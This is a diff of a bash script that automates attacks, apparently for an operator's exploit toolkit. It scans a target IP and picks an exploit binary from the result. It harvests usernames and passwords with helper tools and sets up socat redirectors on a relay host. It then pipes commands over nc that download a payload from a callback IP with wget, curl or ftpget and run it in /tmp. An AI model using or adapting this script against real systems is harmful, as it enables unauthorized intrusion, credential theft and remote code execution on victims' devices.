@@ -1,8 +1,11 @@
 #!/usr/bin/env bash
 
-DIR="/opt/tools/BlackMarket_Toolkit_12_25"
+# Automatically cause Chaos
 
-GETIP=$(ip -br a | awk '/eth1/ {print $3}' | sed 's/...$//')
+DIR="/opt/tools/BlackMarket_Toolkit_12_25"
+REMOTE_CMD_UDP="nohup socat -dd udp4-l:53043,fork,reuseaddr udp4:10.20.10.1:53043 >/dev/null 2>&1 </dev/null &"
+REMOTE_CMD_TCP1="nohup socat -dd tcp4-l:53043,fork,reuseaddr tcp4:10.20.10.1:53043 >/dev/null 2>&1 </dev/null &"
+REMOTE_CMD_TCP2="nohup socat -dd tcp4-l:4343,fork,reuseaddr tcp4:10.20.10.1:4343 >/dev/null 2>&1 </dev/null &"
 
 if [[ -d $DIR ]]; then
 		echo "Tools Mounted!"
@@ -10,10 +13,14 @@ if [[ -d $DIR ]]; then
 		while true; do
 			read -rep "Tools not Mounted! Do you want to mount?(y/n): " MOUNT
 			case "${MOUNT}" in
-				y|y) sudo mount /dev/sdc1
-					if [[ -d $DIR ]]; then
-						echo "Tools Successfully Mounted!"
-						exit
+				y|y)
+					if ! lsblk /dev/sdc1 >/dev/null 2>&1  ; then
+						echo "Plug in your fucking drive idiot."
+						exit 1
+					elif [[ -d $DIR ]]; then
+					       sudo mount /dev/sdc1
+				       	       echo "Tools successfully mounted!"
+						exit 0	       
 					fi
 					;;
 				n|N) echo "Exiting"
@@ -25,84 +32,260 @@ if [[ -d $DIR ]]; then
 fi
 
 
+set_remote(){
+	while true; do
+		read -rep "Remote Ops?(y/n): " REMOTE
+		case $REMOTE in
+		y) REMOTE="1" 
+			break	
+			;;
+		n) REMOTE="0" 
+			break
+			;;
+		*) echo "Invalid!"
+			;;
+		esac
+	done
+}
+
 set_target(){
 	read -rep "Target IP: " TGTIP
 }
 
+set_cb(){
+	read -rep "Callback IP: " CB
+}
 
 silk_road(){
+	echo "Running SilkRoad!"
 	mapfile -t RESULTS < <($DIR/SilkRoad_x86_64 -t "${TGTIP}" | grep -A 10 "Results" | tr -d '-')
 }
 
+
+
 get_shell(){
-	payload=""
 	tool=$(echo ${RESULTS[5]} | awk '{print $1}')
+	rack=$(echo ${RESULTS[6]} | awk '{print $1}')
+	arch=$(echo ${RESULTS[1]} | awk '{print $4}')
 	case $tool in
 		Kelly) echo "its (probably) Kelly!"
 			sleep 1
+			if [[ $REMOTE -eq 1 ]]; then
+				echo "Remote Mode set to ($REMOTE):"
+				ssh -qT -n blue "$REMOTE_CMD_UDP" 
+			fi
 			sudo pkill ucs
 			echo "Starting UCS!" 
 			cd /home/user/jest/kelly
 			ucs -f a > $HOME/logs/ucs/ucs-kelly.log &
-			$DIR/Kelly_x86_64_gnu -t "${TGTIP}" -c ${GETIP} -f a
+			$DIR/Kelly_x86_64_gnu -t "${TGTIP}" -c ${CB} -f a
 			;;
 
 		James) echo "Its (probably) James! We need to use Bonnie to grab creds!"
 			sleep 1
-			user=$($DIR/Bonnie_x86_64_gnu -t "$TGTIP" | sed -n '5p' | sed s/:/' '/g | awk '{print $4}')
-			pass=$($DIR/Bonnie_x86_64_gnu -t "$TGTIP" | sed -n '5p' | sed s/:/' '/g | awk '{print $5}')
+			if [[ $REMOTE -eq 1 ]]; then
+				echo "Remote Mode set to ($REMOTE):"
+				ssh -qT -n blue "$REMOTE_CMD_TCP1" 
+				ssh -qT -n blue "$REMOTE_CMD_TCP2" 
+			fi
+			USER=$($DIR/Bonnie_x86_64_gnu -t "$TGTIP" | sed -n '5p' | sed s/:/' '/g | awk '{print $4}')
+			PASS=$($DIR/Bonnie_x86_64_gnu -t "$TGTIP" | sed -n '5p' | sed s/:/' '/g | awk '{print $5}')
 			sudo pkill ucs
 			echo "Starting UCS!" 
 			cd /home/user/jest/james
-			ucs -m ftp -f a > $HOME/logs/ucs-james.log &
-			$DIR/James_x86_64_gnu -t "${TGTIP}" -u "${user}" --password "${pass}" -c ${GETIP} -f a
+			ucs -m ftp --data-port 4343 -f a > $HOME/logs/ucs-james.log &
+			$DIR/James_x86_64_gnu -t "${TGTIP}" -u "${USER}" --password "${PASS}" -c ${CB} -f a
 			;;
 
 		Cassidy) echo "its (probably) Cassidy!"
 			sleep 1
+			if [[ $REMOTE -eq 1 ]]; then
+				echo "Remote Mode set to ($REMOTE):"
+				ssh -qT -n blue "$REMOTE_CMD_TCP1" 
+			fi
 			sudo pkill ucs
 			echo "Starting UCS!" 
 			cd /home/user/jest/cassidy
 			ucs -f a > $HOME/logs/ucs/ucs-cassidy.log &
-			$DIR/Cassidy_x86_64_gnu -t "${TGTIP}" -c ${GETIP} -f a
+			$DIR/Cassidy_x86_64_gnu -t "${TGTIP}" -c ${CB} -f a
 			;;
 
 		Dillinger) echo "its (probably) Dillinger!"
 			sleep 1
+			if [[ $REMOTE -eq 1 ]]; then
+				echo "Remote Mode set to ($REMOTE):"
+				ssh -qT -n blue "$REMOTE_CMD_TCP1" 
+			fi
 			sudo pkill ucs
 			echo "Starting UCS!" 
 			cd /home/user/jest/dillinger
 			ucs -f a > $HOME/logs/ucs/ucs-dillinger.log &
-			$DIR/Dillinger_x86_64_gnu -t "${TGTIP}" -c ${GETIP} -f a
+			$DIR/Dillinger_x86_64_gnu -t "${TGTIP}" -c ${CB} -f a
 			;;
 
 		Capelli) echo "its (probably) Capelli!"
 			sleep 1
+			if [[ $REMOTE -eq 1 ]]; then
+				echo "Remote Mode set to ($REMOTE):"
+				ssh -qT -n blue "$REMOTE_CMD_TCP1" 
+				ssh -qT -n blue "$REMOTE_CMD_TCP2" 
+			fi
 			sudo pkill ucs
 			echo "Starting UCS!" 
 			cd /home/user/jest/capelli
-			ucs -m ftp -f a > $HOME/logs/ucs/ucs-capelli.log &
+			ucs -m ftp --data-port 4343 -f a > $HOME/logs/ucs/ucs-capelli.log &
 			$DIR/Capelli_x86_64_gnu -t "${TGTIP}" 
 			sleep 1
-			echo "cd /tmp && ftpget -P 53043 "${GETIP}" a a && chmod +x a && ./a" | nc -w 3 192.168.1.1 53043
+			echo -e "cd /tmp\nftpget -P 53043 "${CB}" a a\nchmod +x a\n./a" | nc -w 3 192.168.1.1 53043
 			;;
 
 		Clyde) echo "Its (probably) Clyde! We need to use Bonnie to grab creds!"
 			sleep 1
-			user=$($DIR/Bonnie_x86_64_gnu -t "$TGTIP" | sed -n '5p' | sed s/:/' '/g | awk '{print $4}')
-			pass=$($DIR/Bonnie_x86_64_gnu -t "$TGTIP" | sed -n '5p' | sed s/:/' '/g | awk '{print $5}')
+			if [[ $REMOTE -eq 1 ]]; then
+				echo "Remote Mode set to ($REMOTE):"
+				ssh -qT -n blue "$REMOTE_CMD_TCP1" 
+				ssh -qT -n blue "$REMOTE_CMD_TCP2" 
+			fi
+			USER=$($DIR/Bonnie_x86_64_gnu -t "$TGTIP" | sed -n '5p' | sed s/:/' '/g | awk '{print $4}')
+			PASS=$($DIR/Bonnie_x86_64_gnu -t "$TGTIP" | sed -n '5p' | sed s/:/' '/g | awk '{print $5}')
 			sudo pkill ucs
 			echo "Starting UCS!" 
 			cd /home/user/jest/clyde
-			ucs -m ftp -f a > $HOME/logs/ucs-clyde.log &
-			$DIR/James_x86_64_gnu -t "${TGTIP}" -u "${user}" --password "${pass}" -c ${GETIP} -f a
+			ucs -m ftp --data-port 4343 -f a > $HOME/logs/ucs/ucs-clyde.log &
+			$DIR/Clyde_x86_64_gnu -t "${TGTIP}" -u "${USER}" --password "${PASS}" -c ${CB} -f a
 			;;
 
+		Capone) echo "its (probably) Capone!"
+			sleep 1
+			if [[ $REMOTE -eq 1 ]]; then
+				echo "Remote Mode set to ($REMOTE):"
+				ssh -qT -n blue "$REMOTE_CMD_TCP1" 
+				ssh -qT -n blue "$REMOTE_CMD_TCP2" 
+			fi
+			sudo pkill ucs
+			echo "Starting UCS!" 
+			cd /home/user/jest/capone
+			ucs -m ftp --data-port 4343 \
+			-f a > $HOME/logs/ucs/ucs-capone.log &
+			$DIR/Capone_x86_64_gnu -t "${TGTIP}" -c ${CB} -f a
+			;;
+
+		Hardin) echo "its (probably) Hardin!"
+			sleep 1
+			if [[ $REMOTE -eq 1 ]]; then
+				echo "Remote Mode set to ($REMOTE):"
+				ssh -qT -n blue "$REMOTE_CMD_TCP1" 
+				ssh -qT -n blue "$REMOTE_CMD_TCP2" 
+			fi
+			sudo pkill ucs
+			echo "Starting UCS!" 
+			cd /home/user/jest/hardin
+			ucs -m ftp --data-port 4343 -f a > $HOME/logs/ucs/ucs-hardin.log &
+			$DIR/Hardin_x86_64_gnu -t "${TGTIP}" -c ${CB} -f a
+			;;
+
+		Turpin) echo "its (probably) Turpin!"
+			sleep 1
+			if [[ $REMOTE -eq 1 ]]; then
+				echo "Remote Mode set to ($REMOTE):"
+				ssh -qT -n blue "$REMOTE_CMD_TCP1" 
+			fi
+			sudo pkill ucs
+			echo "Starting UCS!" 
+			if [[ $arch == aarch64 ]]; then
+				cd /home/user/jest/turpin/aarch64
+			else	
+				cd /home/user/jest/turpin/mips
+			fi
+			ucs -f a > $HOME/logs/ucs/ucs-turpin.log &
+			$DIR/Turpin_x86_64_gnu -t "${TGTIP}" 
+			sleep 1
+			echo -e "cd /tmp\nwget http://"${CB}":53043/a\nchmod +x a\n./a" \
+			| nc -w 3 "${TGTIP}" 53043
+			;;
+
+		Gillis) echo "Its (probably) Ringo! We need to use Gillis to grab creds!"
+			sleep 1
+			if [[ $REMOTE -eq 1 ]]; then
+				echo "Remote Mode set to ($REMOTE):"
+				ssh -qT -n blue "$REMOTE_CMD_UDP" 
+			fi
+			USER=$($DIR/Gillis_x86_64_gnu -t "$TGTIP" | sed -n '5p' | sed s/:/' '/g | awk '{print $4}')
+			PASS=$($DIR/Gillis_x86_64_gnu -t "$TGTIP" | sed -n '5p' | sed s/:/' '/g | awk '{print $5}')
+			sudo pkill ucs
+			echo "Starting UCS!" 
+			cd /home/user/jest/ringo
+			ucs -f a > $HOME/logs/ucs/ucs-ringo.log &
+			$DIR/Ringo_x86_64_gnu -t "${TGTIP}" -u "${USER}" --password "${PASS}" -c ${CB} -f a
+			;;
+
+		Teach) echo "Its (probably) Teach! We need to use Roberts to grab creds!"
+			sleep 1
+			if [[ $REMOTE -eq 1 ]]; then
+				echo "Remote Mode set to ($REMOTE):"
+				ssh -qT -n blue "$REMOTE_CMD_TCP1" 
+			fi
+			USER=$($DIR/Roberts_x86_64_gnu -t "$TGTIP" | sed -n '5p' | sed s/:/' '/g | awk '{print $4}')
+			PASS=$($DIR/Roberts_x86_64_gnu -t "$TGTIP" | sed -n '5p' | sed s/:/' '/g | awk '{print $5}')
+			sudo pkill ucs
+			echo "Starting UCS!" 
+			if [[ $arch == arm ]]; then
+				cd /home/user/jest/teach/arm
+			else	
+				cd /home/user/jest/teach/mipsle
+			fi
+			ucs -f a > $HOME/logs/ucs/ucs-teach.log &
+			$DIR/Teach_x86_64_gnu -t "${TGTIP}" -u "${USER}" --password "${PASS}" -c ${CB} -f a
+			;;
+
+		Roberts) 
+			if [[ $rack == "Rackham" ]]; then
+				echo "Its (probably) Rackham! We need to use Roberts to grab creds!"
+			else
+				echo "Its (probably) just Roberts! We can only grab creds!"
+			fi
+			sleep 1
+			if [[ $REMOTE -eq 1 ]]; then
+				echo "Remote Mode set to ($REMOTE):"
+				ssh -qT -n blue "$REMOTE_CMD_TCP1" 
+			fi
+			USER=$($DIR/Roberts_x86_64_gnu -t "$TGTIP" | sed -n '5p' | sed s/:/' '/g | awk '{print $4}')
+			PASS=$($DIR/Roberts_x86_64_gnu -t "$TGTIP" | sed -n '5p' | sed s/:/' '/g | awk '{print $5}')
+			sudo pkill ucs
+			echo "Starting UCS!" 
+			cd /home/user/jest/rackham
+			ucs -f a > $HOME/logs/ucs/ucs-rackham.log &
+			$DIR/Rackham_x86_64_gnu -t "${TGTIP}" --username "${USER}" --password "${PASS}" 
+			echo -e "cd /tmp\ncurl http://"${CB}":53043/a --output a\nchmod +x a\n./a" \
+			| nc -w 3 "${TGTIP}" 53043
+			;;
+
+		Barker) 
+			if [[ $rack == "Rackham" ]]; then
+				echo "Its (probably) Rackham! We need to use Roberts to grab creds!"
+			else
+				echo "Its (probably) just Roberts! We can only grab creds!"
+			fi
+			sleep 1
+			if [[ $REMOTE -eq 1 ]]; then
+				echo "Remote Mode set to ($REMOTE):"
+				ssh -qT -n blue "$REMOTE_CMD_TCP1" 
+			fi
+			USER=$($DIR/Barker_x86_64_gnu -t "$TGTIP" | sed -n '5p' | sed s/:/' '/g | awk '{print $4}')
+			PASS=$($DIR/Barker_x86_64_gnu -t "$TGTIP" | sed -n '5p' | sed s/:/' '/g | awk '{print $5}')
+			sudo pkill ucs
+			echo "Starting UCS!" 
+			cd /home/user/jest/rackham
+			ucs -f a > $HOME/logs/ucs/ucs-rackham.log &
+			$DIR/Rackham_x86_64_gnu -t "${TGTIP}" --username "${USER}" --password "${PASS}" 
+			echo -e "cd /tmp\ncurl http://"${CB}":53043/a --output a\nchmod +x a\n./a" \
+			| nc -w 3 "${TGTIP}" 53043
+			;;
 	esac
 }
 
-
-
-set_target
-silk_road
-get_shell
+set_remote || exit 1
+set_target || exit 1
+set_cb || exit 1
+silk_road || exit 1
+get_shell || exit 1
